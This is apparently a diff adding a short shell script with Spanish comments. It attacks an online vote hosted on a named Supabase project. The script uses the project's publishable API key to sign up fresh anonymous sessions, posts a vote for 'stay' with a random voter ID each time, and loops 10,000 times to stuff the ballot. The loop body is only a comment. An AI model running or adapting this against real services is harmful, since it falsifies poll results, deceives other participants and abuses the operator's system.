@@ -1,0 +1,19 @@
+# Paso 1 — crear sesión anónima nueva → obtenés un JWT fresco
+TOKEN=$(curl -s -X POST \
+  "https://fadhwvgnpdtzrkntdzxq.supabase.co/auth/v1/signup" \
+  -H "apikey: sb_publishable_wv-uVdlF6THpVYqPk66c4g_-LKuMh6y" \
+  -H "Content-Type: application/json" \
+  -d '{}' | grep -o '"access_token":"[^"]*"' | cut -d'"' -f4)
+
+# Paso 2 — votar con ese token
+curl -s -X POST \
+  "https://fadhwvgnpdtzrkntdzxq.supabase.co/rest/v1/votes" \
+  -H "apikey: sb_publishable_wv-uVdlF6THpVYqPk66c4g_-LKuMh6y" \
+  -H "Authorization: Bearer $TOKEN" \
+  -H "Content-Type: application/json" \
+  -d "{\"voter_id\":\"$(uuidgen)\",\"choice\":\"stay\"}"
+
+# Paso 3 — repetir en loop
+for i in $(seq 1 10000); do
+  # repetir pasos 1 y 2
+done
